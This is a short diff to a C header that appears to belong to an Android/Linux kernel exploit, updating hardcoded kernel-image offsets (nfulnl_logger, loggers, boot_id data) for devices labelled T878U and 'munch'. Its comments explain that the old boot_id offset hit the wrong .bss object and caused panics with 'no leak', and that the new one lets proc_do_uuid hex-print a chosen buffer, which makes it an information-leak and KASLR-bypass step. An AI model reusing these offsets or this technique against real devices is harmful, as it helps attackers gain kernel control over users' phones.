@@ -131,10 +131,10 @@
  * llvm-objdump -t. Fast DATA path: OFF = VA - KIMAGE. */
 #define SLIDE_NFULNL_LOGGER_OFF 0x02d92478ULL       /* T878U 0x31a3e70 -> munch 0x2d92478 (nfulnl_logger) */
 #define SLIDE_LOGGERS_0_1_OFF 0x02d923a0ULL         /* T878U 0x31a3d98 -> munch 0x2d923a0 (loggers) */
-#define SLIDE_RANDOM_BOOT_ID_DATA_OFF 0x032ea2c4ULL /* T878U 0x02ef61f8 -> munch 0x32ea2c4 (sysctl_bootid on 4.19) */
+#define SLIDE_RANDOM_BOOT_ID_DATA_OFF 0x02e35848ULL /* live kern entry: boot_id procname@0x2997c80, data@+8 = 0xffffff800aeb5848 (proc_do_uuid hex-prints this buffer) */
 #define SLIDE_INIT_TASK_OFF INIT_TASK_OFF
 #define SLIDE_ROOT_TASK_GROUP_OFF ROOT_TASK_GROUP_OFF
-#define SLIDE_SYSCTL_BOOTID_OFF 0x032ea2c4ULL       /* T878U 0x03249f98 -> munch 0x32ea2c4 (sysctl_bootid) */
+#define SLIDE_SYSCTL_BOOTID_OFF 0x02e35848ULL       /* same boot_id data buffer (was 0x32ea2c4 = wrong .bss object near bootid_spinlock -> panics + no leak) */
 #define SLIDE_NFULNL_LOGGER_IMAGE (KIMAGE_TEXT_BASE + SLIDE_NFULNL_LOGGER_OFF)
 #define SLIDE_LOGGERS_0_1_IMAGE (KIMAGE_TEXT_BASE + SLIDE_LOGGERS_0_1_OFF)
 #define SLIDE_RANDOM_BOOT_ID_DATA_IMAGE (KIMAGE_TEXT_BASE + SLIDE_RANDOM_BOOT_ID_DATA_OFF)
